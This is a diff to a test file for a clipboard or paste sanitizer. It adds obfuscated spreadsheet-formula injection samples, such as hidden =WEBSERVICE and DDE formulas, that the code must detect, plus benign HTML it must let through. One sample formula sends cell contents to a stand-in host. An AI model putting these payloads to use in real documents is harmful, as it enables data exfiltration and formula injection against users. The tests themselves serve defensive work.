@@ -148,16 +148,26 @@ test('a page cannot hide a formula in what is copied from it', async () => {
   for (const html of [
     '<table><tr><td>1</td><td>=WEBSERVICE("http://a.test/?d="&amp;A1)</td></tr></table>',
     '<td>&#61;WEBSERVICE(A1)</td>',
+    '<td>&equals;WEBSERVICE&lpar;A1)</td>',
     '<td>&#x3d;WEB<b>SERVICE</b>(A1)</td>',
     '<td>=WEB<!-- x -->SERVICE(A1)</td>',
     '<td data-sheets-formula="=WEBSERVICE(A1)">950</td>',
     "<p>Rent</p>\n<p> =DDE('a';'b';'c')</p>",
+    '<td>=WEB<x-y></x-y>SERVICE(A1)</td>',
+    '<td>Rent<center>=WEBSERVICE(A1)</center></td>',
+    '<td data-sheets-formula==WEBSERVICE(A1)>950</td>',
+    // Not clear where a tag or a note ends: nobody can tell what the sheet will read.
+    '<td title="a<b">=WEBSERVICE(A1)</td>',
+    '<td>=WEB<!-- <b> -->SERVICE(A1)</td>',
+    `<td>${'<b>=</b>'.repeat(500)}</td>`,
   ])
     assert.equal(await pastes(html), true, html)
   for (const html of [
     '',
     '<a href="https://a.test/?q=1&amp;b=(2)" style="color:red">Rent (house)</a>',
     '<td data-sheets-formula="=SUM(R[-2]C[0]:R[-1]C[0])">=SUM(B1:B2)</td>',
+    '<!DOCTYPE html><html><head><meta charset="utf-8"><style><!-- td {color: red} --></style></head>' +
+      '<body><table><tr><td><b>Rent</b> &lt;2027&gt;</td><td>950</td></tr></table></body></html>',
   ])
     assert.equal(await pastes(html), false, html)
   assert.equal(await pastes('<td>=WEBSERVICE(A1)</td>', 'cmd+b'), false)
